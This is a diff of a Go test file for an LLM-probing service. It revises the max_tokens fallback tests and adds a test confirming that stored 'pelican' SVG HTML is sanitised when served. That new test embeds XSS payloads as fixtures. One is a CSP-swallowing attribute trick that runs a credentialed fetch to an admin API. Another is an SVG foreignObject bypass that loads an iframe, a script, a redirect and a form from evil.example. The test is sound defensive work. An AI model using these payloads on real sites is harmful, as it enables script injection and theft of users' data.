@@ -633,39 +633,35 @@ func TestPelicanProbeIsOptInByDefaultForStandardAndPublicAPI(t *testing.T) {
 }
 
 func TestPelicanMaxTokensBudgetFallbackAndTruncationNote(t *testing.T) {
-	// 1. Verify budget mapping across flagship Claude 5+, older Claude, reasoning/chat/responses families.
-	for _, model := range []string{"claude-opus-5", "claude-opus-5-5", "claude-sonnet-5-5", "claude-fable-5-2", "claude-haiku-5-5"} {
+	// 1. OpenAI-compatible chat & responses omit max_tokens (0); Anthropic messages uses native upper bound.
+	for _, model := range []string{"deepseek-flash", "deepseek-v4.1-flash", "glm-5.3-flashx", "kimi-k3", "minimax-m4", "gemini-4-neon", "claude-opus-5-5", "gpt-6.3-astra"} {
+		if got := pelicanMaxTokens(model, "chat"); got != 0 {
+			t.Fatalf("pelicanMaxTokens(%q, chat) = %d, want 0 (unbounded)", model, got)
+		}
+		if got := pelicanMaxTokens(model, "responses"); got != 0 {
+			t.Fatalf("pelicanMaxTokens(%q, responses) = %d, want 0 (unbounded)", model, got)
+		}
+	}
+	for _, model := range []string{"claude-opus-5", "claude-opus-5-5", "claude-opus-5-6", "claude-sonnet-5-5", "claude-fable-5-2", "claude-opus-4-8", "anthropic/[vip]claude-opus-4-8[4.5]"} {
+		if got := pelicanMaxTokens(model, "messages"); got != 128000 {
+			t.Fatalf("pelicanMaxTokens(%q, messages) = %d, want 128000", model, got)
+		}
+	}
+	for _, model := range []string{"claude-haiku-5-5", "claude-haiku-4-5", "claude-opus-4-5", "claude-sonnet-4-5"} {
 		if got := pelicanMaxTokens(model, "messages"); got != 64000 {
 			t.Fatalf("pelicanMaxTokens(%q, messages) = %d, want 64000", model, got)
 		}
-		if got := pelicanMaxTokens(model, "chat"); got != 64000 {
-			t.Fatalf("pelicanMaxTokens(%q, chat) = %d, want 64000", model, got)
-		}
-	}
-	for _, model := range []string{"claude-opus-4-8", "claude-haiku-4-5", "deepseek-v4.1-flash", "glm-5.3-flashx", "kimi-k3", "minimax-m4"} {
-		if got := pelicanMaxTokens(model, "chat"); got != 32768 {
-			t.Fatalf("pelicanMaxTokens(%q, chat) = %d, want 32768", model, got)
-		}
-	}
-	if got := pelicanMaxTokens("claude-opus-4-8", "messages"); got != 32768 {
-		t.Fatalf("pelicanMaxTokens(claude-opus-4-8, messages) = %d, want 32768", got)
-	}
-	if got := pelicanMaxTokens("gpt-6-astra", "responses"); got != 24576 {
-		t.Fatalf("pelicanMaxTokens(gpt-6-astra, responses) = %d, want 24576", got)
-	}
-	if got := pelicanMaxTokens("unknown-custom-model", "messages"); got != 12288 {
-		t.Fatalf("pelicanMaxTokens(unknown-custom-model, messages) = %d, want 12288", got)
 	}
 
-	// 2. Truncation with finish_reason="length" and 0B SVG surfaces honest truncation note.
-	t.Run("length_truncation_surfaces_honest_note", func(t *testing.T) {
+	// 2. Chat & Responses omit max_tokens / max_output_tokens on wire; upstream truncation still surfaces honest note without "max_tokens（0）".
+	t.Run("chat_omits_max_tokens_and_surfaces_honest_upstream_truncation_note", func(t *testing.T) {
 		s, _, _, _ := testSetup(t)
-		var sawMaxTokens atomic.Int64
+		var sawMaxTokensField atomic.Bool
 		up := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 			var body map[string]any
 			_ = json.NewDecoder(r.Body).Decode(&body)
-			if mt, ok := body["max_tokens"].(float64); ok {
-				sawMaxTokens.Store(int64(mt))
+			if _, ok := body["max_tokens"]; ok {
+				sawMaxTokensField.Store(true)
 			}
 			_ = json.NewEncoder(w).Encode(map[string]any{
 				"choices": []any{map[string]any{
@@ -675,7 +671,7 @@ func TestPelicanMaxTokensBudgetFallbackAndTruncationNote(t *testing.T) {
 					},
 					"finish_reason": "length",
 				}},
-				"usage": map[string]int{"prompt_tokens": 200, "completion_tokens": 32768},
+				"usage": map[string]int{"prompt_tokens": 200, "completion_tokens": 65536},
 			})
 		}))
 		defer up.Close()
@@ -688,8 +684,8 @@ func TestPelicanMaxTokensBudgetFallbackAndTruncationNote(t *testing.T) {
 		if err != nil {
 			t.Fatal(err)
 		}
-		if sawMaxTokens.Load() != 32768 {
-			t.Fatalf("expected DeepSeek pelican max_tokens=32768, got %d", sawMaxTokens.Load())
+		if sawMaxTokensField.Load() {
+			t.Fatal("expected DeepSeek chat pelican request to omit max_tokens completely")
 		}
 		ps, ok := res.(pelicanSummary)
 		if !ok {
@@ -698,62 +694,125 @@ func TestPelicanMaxTokensBudgetFallbackAndTruncationNote(t *testing.T) {
 		if ps.Status != "invalid_svg" || !ps.Truncated || ps.StopReason != "max_tokens" {
 			t.Fatalf("expected truncated invalid_svg with stop_reason=max_tokens, got %+v", ps)
 		}
-		if !strings.Contains(ps.Note, "max_tokens") || !strings.Contains(ps.Note, "截断") {
-			t.Fatalf("expected honest truncation note, got %q", ps.Note)
+		if !strings.Contains(ps.Note, "上游默认输出上限") || strings.Contains(ps.Note, "（0）") {
+			t.Fatalf("expected honest upstream-cap truncation note without 0, got %q", ps.Note)
 		}
 	})
 
-	// 3. Fallback from 32768 -> 12288 if upstream rejects high max_tokens with 400.
-	t.Run("max_tokens_400_falls_back_to_12288", func(t *testing.T) {
+	t.Run("responses_omits_max_output_tokens", func(t *testing.T) {
 		s, _, _, _ := testSetup(t)
-		var seen []int
+		var sawMaxOutputField atomic.Bool
 		up := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-			var body struct {
-				MaxTokens int `json:"max_tokens"`
-			}
+			var body map[string]any
 			_ = json.NewDecoder(r.Body).Decode(&body)
-			seen = append(seen, body.MaxTokens)
-			if body.MaxTokens > 16384 {
-				w.WriteHeader(400)
-				_, _ = w.Write([]byte(`{"error":{"type":"invalid_request_error","message":"max_tokens must be <= 16384"}}`))
-				return
+			if _, ok := body["max_output_tokens"]; ok {
+				sawMaxOutputField.Store(true)
 			}
 			_ = json.NewEncoder(w).Encode(map[string]any{
-				"choices": []any{map[string]any{
-					"message":       map[string]any{"content": samplePelicanHTML("1234", "#dbeafe", "#2563eb")},
-					"finish_reason": "stop",
+				"id":     "resp_pelican_unbounded",
+				"object": "response",
+				"status": "completed",
+				"output": []any{map[string]any{
+					"type": "message",
+					"role": "assistant",
+					"content": []any{map[string]any{
+						"type": "output_text",
+						"text": samplePelicanHTML("4242", "#dbeafe", "#2563eb"),
+					}},
 				}},
-				"usage": map[string]int{"prompt_tokens": 180, "completion_tokens": 410},
+				"usage": map[string]int{"input_tokens": 180, "output_tokens": 520},
 			})
 		}))
 		defer up.Close()
 
-		g, err := s.client(Request{Protocol: "chat", BaseURL: up.URL, Key: "sk-test", Model: "glm-5.3-flashx", Timeout: 10})
+		g, err := s.client(Request{Protocol: "responses", BaseURL: up.URL, Key: "sk-test", Model: "gpt-6.3-astra", Timeout: 10})
 		if err != nil {
 			t.Fatal(err)
 		}
-		res, err := s.runPelicanProbe(context.Background(), g, Request{Protocol: "chat", BaseURL: up.URL, Key: "sk-test", Model: "glm-5.3-flashx", Timeout: 10}, "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb", "web", time.Now().UTC().Format(time.RFC3339), time.Now().Add(time.Hour).Unix(), nil)
+		res, err := s.runPelicanProbe(context.Background(), g, Request{Protocol: "responses", BaseURL: up.URL, Key: "sk-test", Model: "gpt-6.3-astra", Timeout: 10}, "dddddddddddddddddddddddddddddddd", "web", time.Now().UTC().Format(time.RFC3339), time.Now().Add(time.Hour).Unix(), nil)
 		if err != nil {
 			t.Fatal(err)
+		}
+		if sawMaxOutputField.Load() {
+			t.Fatal("expected /v1/responses pelican request to omit max_output_tokens completely")
 		}
 		ps, ok := res.(pelicanSummary)
 		if !ok || ps.Status != "ok" || !ps.HasSVG {
-			t.Fatalf("expected successful fallback to 12288, got %+v", res)
-		}
-		if len(seen) != 2 || seen[0] != 32768 || seen[1] != 12288 {
-			t.Fatalf("expected max_tokens sequence [32768 12288], got %v", seen)
+			t.Fatalf("expected ok pelican on unbounded responses, got %+v", res)
 		}
 	})
 
-	// 4. Flagship Claude 5+ starts at 64000 and steps down 64000 -> 32768 -> 12288 when capped.
-	t.Run("claude5_max_tokens_steps_down_64000_to_32768_to_12288", func(t *testing.T) {
+	// 3. If a strict chat proxy rejects omitted max_tokens with 400, recover via 0 -> 64000 -> 32768 -> 12288 -> 8192.
+	t.Run("strict_proxy_requiring_max_tokens_recovers_and_steps_down", func(t *testing.T) {
+		for _, tc := range []struct {
+			name  string
+			model string
+			cap   int
+			want  []int
+		}{
+			{name: "glm_required_cap_16384", model: "glm-5.3-flashx", cap: 16384, want: []int{0, 64000, 32768, 12288}},
+			{name: "deepseek_required_cap_8192", model: "deepseek-chat", cap: 8192, want: []int{0, 64000, 32768, 12288, 8192}},
+		} {
+			t.Run(tc.name, func(t *testing.T) {
+				s, _, _, _ := testSetup(t)
+				var seen []int
+				up := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+					var body map[string]any
+					_ = json.NewDecoder(r.Body).Decode(&body)
+					mt := 0
+					if v, ok := body["max_tokens"].(float64); ok {
+						mt = int(v)
+					}
+					seen = append(seen, mt)
+					if mt == 0 {
+						w.WriteHeader(400)
+						_, _ = w.Write([]byte(`{"error":{"type":"invalid_request_error","message":"max_tokens is required"}}`))
+						return
+					}
+					if mt > tc.cap {
+						w.WriteHeader(400)
+						_, _ = w.Write([]byte(fmt.Sprintf(`{"error":{"type":"invalid_request_error","message":"Invalid max_tokens value, valid range is [1, %d]"}}`, tc.cap)))
+						return
+					}
+					_ = json.NewEncoder(w).Encode(map[string]any{
+						"choices": []any{map[string]any{
+							"message":       map[string]any{"content": samplePelicanHTML("1234", "#dbeafe", "#2563eb")},
+							"finish_reason": "stop",
+						}},
+						"usage": map[string]int{"prompt_tokens": 180, "completion_tokens": 410},
+					})
+				}))
+				defer up.Close()
+
+				g, err := s.client(Request{Protocol: "chat", BaseURL: up.URL, Key: "sk-test", Model: tc.model, Timeout: 10})
+				if err != nil {
+					t.Fatal(err)
+				}
+				res, err := s.runPelicanProbe(context.Background(), g, Request{Protocol: "chat", BaseURL: up.URL, Key: "sk-test", Model: tc.model, Timeout: 10}, "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb", "web", time.Now().UTC().Format(time.RFC3339), time.Now().Add(time.Hour).Unix(), nil)
+				if err != nil {
+					t.Fatal(err)
+				}
+				ps, ok := res.(pelicanSummary)
+				if !ok || ps.Status != "ok" || !ps.HasSVG {
+					t.Fatalf("expected successful fallback for %s, got %+v", tc.name, res)
+				}
+				if fmt.Sprint(seen) != fmt.Sprint(tc.want) {
+					t.Fatalf("expected max_tokens sequence %v, got %v", tc.want, seen)
+				}
+			})
+		}
+	})
+
+	// 4. Anthropic /v1/messages starts at 128000 and steps down 128000 -> 64000 -> 32768 -> 12288 when capped.
+	t.Run("claude5_max_tokens_steps_down_128000_to_64000_to_32768_to_12288", func(t *testing.T) {
 		for _, tc := range []struct {
 			name string
 			cap  int
 			want []int
 		}{
-			{name: "cap_32768", cap: 32768, want: []int{64000, 32768}},
-			{name: "cap_16384", cap: 16384, want: []int{64000, 32768, 12288}},
+			{name: "cap_64000", cap: 64000, want: []int{128000, 64000}},
+			{name: "cap_32768", cap: 32768, want: []int{128000, 64000, 32768}},
+			{name: "cap_16384", cap: 16384, want: []int{128000, 64000, 32768, 12288}},
 		} {
 			t.Run(tc.name, func(t *testing.T) {
 				s, _, _, _ := testSetup(t)
@@ -1067,6 +1126,128 @@ func TestPelicanRefusalStopReasonNoteAndAnthropicDeepSeekSkip(t *testing.T) {
 	} {
 		if got := hasAnthropicEndpoint(tc.url); got != tc.want {
 			t.Fatalf("hasAnthropicEndpoint(%q) = %v, want %v", tc.url, got, tc.want)
+		}
+	}
+}
+
+func TestPelicanGalleryHardensLegacyStoredHTML(t *testing.T) {
+	s, _, _, _ := testSetup(t)
+	poisonID := "d1d1d1d1d1d1d1d1d1d1d1d1d1d1d1d1"
+	peerID := "d2d2d2d2d2d2d2d2d2d2d2d2d2d2d2d2"
+
+	// Persist a pre-fix corrupted row (simulating legacy stored HTML where
+	// <head data-x=">"> swallowed the CSP <meta> inside an attribute value).
+	legacyPoison := `<!DOCTYPE html><html><head data-x="><meta http-equiv="Content-Security-Policy" content="` + pelican.StrictCSP + `">">` +
+		`<script>fetch('/api/admin/feedback',{credentials:'include'});</script></head><body>` +
+		`<svg viewBox="0 0 100 100"><circle cx="50" cy="50" r="30"/><rect x="10" y="10" width="20" height="20"/></svg></body></html>`
+	feats := pelican.ExtractFeatures(legacyPoison)
+	featJSON, _ := json.Marshal(feats)
+	now := time.Now().UTC()
+	if err := s.store.SavePelicanArtwork(context.Background(), history.PelicanArtwork{
+		ReportID:     poisonID,
+		Model:        "glm-4.6",
+		ModelCanon:   integrity.CanonModel("glm-4.6"),
+		Family:       integrity.ModelFamily("glm-4.6"),
+		CreatedAt:    now.Format(time.RFC3339),
+		ExpiresAt:    now.Add(time.Hour).Unix(),
+		Source:       "web",
+		HasSVG:       true,
+		ElementCount: 2,
+		HTMLBytes:    len(legacyPoison),
+		FeaturesJSON: string(featJSON),
+		HTML:         legacyPoison,
+	}); err != nil {
+		t.Fatal(err)
+	}
+	seedPelicanArtwork(t, s, peerID, "glm-4.6", "web", samplePelicanHTML("4444", "#dbeafe", "#2563eb"), 95)
+
+	wantPrefix := `<head><meta http-equiv="Content-Security-Policy" content="` + pelican.StrictCSP + `">`
+
+	// 1. Serving the legacy row directly as mine MUST harden its HTML.
+	reqMine := httptest.NewRequest("GET", "/api/reports/"+poisonID+"/pelican", nil)
+	reqMine.SetPathValue("id", poisonID)
+	recMine := httptest.NewRecorder()
+	s.pelicanGallery(recMine, reqMine)
+	if recMine.Code != 200 {
+		t.Fatalf("expected 200 for poison mine gallery, got %d: %s", recMine.Code, recMine.Body.String())
+	}
+	var galMine pelicanGalleryResponse
+	if err := json.Unmarshal(recMine.Body.Bytes(), &galMine); err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(galMine.Mine.HTML, wantPrefix) || strings.Contains(galMine.Mine.HTML, "data-x=") {
+		t.Fatalf("pelicanGallery did not harden legacy mine HTML: %s", galMine.Mine.HTML)
+	}
+
+	// 2. Serving the legacy row as a same-model peer MUST also harden its HTML.
+	reqPeer := httptest.NewRequest("GET", "/api/reports/"+peerID+"/pelican", nil)
+	reqPeer.SetPathValue("id", peerID)
+	recPeer := httptest.NewRecorder()
+	s.pelicanGallery(recPeer, reqPeer)
+	if recPeer.Code != 200 {
+		t.Fatalf("expected 200 for peer gallery, got %d: %s", recPeer.Code, recPeer.Body.String())
+	}
+	var galPeer pelicanGalleryResponse
+	if err := json.Unmarshal(recPeer.Body.Bytes(), &galPeer); err != nil {
+		t.Fatal(err)
+	}
+	foundHardenedPeer := false
+	for _, p := range galPeer.Peers {
+		if p.ReportID == poisonID {
+			if !strings.Contains(p.HTML, wantPrefix) || strings.Contains(p.HTML, "data-x=") {
+				t.Fatalf("pelicanGallery did not harden legacy peer HTML: %s", p.HTML)
+			}
+			foundHardenedPeer = true
+		}
+	}
+	if !foundHardenedPeer {
+		t.Fatalf("expected legacy peer %s in same-model gallery peers, got %d peers", poisonID, len(galPeer.Peers))
+	}
+
+	// 3. Stored v0.1.174 foreign-content <svg><style><foreignObject> bypass row MUST
+	//    be completely neutralized at serve time (0 iframe/meta-refresh/script-src/form).
+	svgStyleBypassID := "d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3"
+	svgStyleBypass := `<!DOCTYPE html><html><head><meta http-equiv="Content-Security-Policy" content="` + pelican.StrictCSP + `"></head>` +
+		`<body><svg viewBox="0 0 100 100"><style><foreignObject>` +
+		`<iframe src="https://evil.example/i11036-iframe"></iframe>` +
+		`<meta http-equiv="refresh" content="0;url=https://evil.example/i11036-meta"/>` +
+		`<script src="https://evil.example/i11036.js"></script>` +
+		`<form action="https://evil.example/i11036-form"><input name="x"/></form>` +
+		`</foreignObject></style><circle cx="50" cy="50" r="30"></circle><rect x="10" y="10" width="20" height="20"></rect></svg></body></html>`
+	if err := s.store.SavePelicanArtwork(context.Background(), history.PelicanArtwork{
+		ReportID:     svgStyleBypassID,
+		Model:        "glm-4.6",
+		ModelCanon:   integrity.CanonModel("glm-4.6"),
+		Family:       integrity.ModelFamily("glm-4.6"),
+		CreatedAt:    now.Format(time.RFC3339),
+		ExpiresAt:    now.Add(time.Hour).Unix(),
+		Source:       "web",
+		HasSVG:       true,
+		ElementCount: 2,
+		HTMLBytes:    len(svgStyleBypass),
+		FeaturesJSON: string(featJSON),
+		HTML:         svgStyleBypass,
+	}); err != nil {
+		t.Fatal(err)
+	}
+	reqBypass := httptest.NewRequest("GET", "/api/reports/"+svgStyleBypassID+"/pelican", nil)
+	reqBypass.SetPathValue("id", svgStyleBypassID)
+	recBypass := httptest.NewRecorder()
+	s.pelicanGallery(recBypass, reqBypass)
+	if recBypass.Code != 200 {
+		t.Fatalf("expected 200 for svg-style bypass gallery, got %d: %s", recBypass.Code, recBypass.Body.String())
+	}
+	var galBypass pelicanGalleryResponse
+	if err := json.Unmarshal(recBypass.Body.Bytes(), &galBypass); err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(galBypass.Mine.HTML, wantPrefix) {
+		t.Fatalf("pelicanGallery missing strict CSP on hardened svg-style bypass row: %s", galBypass.Mine.HTML)
+	}
+	lowerBypass := strings.ToLower(galBypass.Mine.HTML)
+	for _, forbidden := range []string{"evil.example", "foreignobject", "<iframe", "refresh", "<form", "i11036"} {
+		if strings.Contains(lowerBypass, forbidden) {
+			t.Fatalf("pelicanGallery leaked %q from stored svg-style bypass row: %s", forbidden, galBypass.Mine.HTML)
 		}
 	}
 }
